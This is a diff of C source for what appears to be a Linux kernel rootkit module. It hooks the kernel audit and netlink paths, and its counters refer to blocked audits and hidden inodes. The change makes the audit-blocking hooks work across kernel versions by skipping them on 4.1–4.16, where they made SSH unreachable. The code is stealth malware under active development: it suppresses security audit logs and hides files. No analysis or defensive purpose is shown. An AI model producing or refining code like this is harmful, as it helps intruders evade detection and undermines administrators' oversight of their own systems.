@@ -669,35 +669,37 @@ static struct ftrace_hook hooks[] = {
     HOOK("audit_log_start",  hook_audit_log_start_kp,  NULL),
     HOOK("netlink_unicast",  hook_netlink_unicast_kp,  NULL),
 };
-#else
-/* 4.1-4.16 (Ubuntu 4.4.x): FTRACE kprobes on audit paths cause SSH
- * interference — disable audit hooks entirely for this range. */
-static struct ftrace_hook hooks[] = { };
-#endif
-#endif
+#endif  /* <4.1 kprobe hooks */
+#endif  /* >=4.17 ftrace hooks OR <4.17 kprobe functions */
 
 notrace int hooking_audit_init(void)
 {
     int ret;
-    
     atomic_set(&blocked_audits, 0);
     atomic_set(&total_audits, 0);
     hidden_inode_count = 0;
-    
-#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+
+#if (LINUX_VERSION_CODE >= KERNEL_VERSION(4,1,0) && LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0))
+    /* 4.1-4.16 (Ubuntu 4.4.x): skip all audit kprobes — FTRACE kprobes on
+     * audit/netlink paths cause SSH to be unreachable after boot. */
+    return 0;
+#elif LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
     ret = fh_install_hooks(hooks, ARRAY_SIZE(hooks));
 #else
     ret = fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
 #endif
     if (ret)
         return ret;
-    
     return 0;
 }
 
 notrace void hooking_audit_exit(void)
 {
+#if (LINUX_VERSION_CODE >= KERNEL_VERSION(4,1,0) && LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0))
+    return;  /* no hooks installed */
+#else
     fh_remove_hooks(hooks, ARRAY_SIZE(hooks));
+#endif
 }
 
 notrace int get_blocked_audit_count(void)
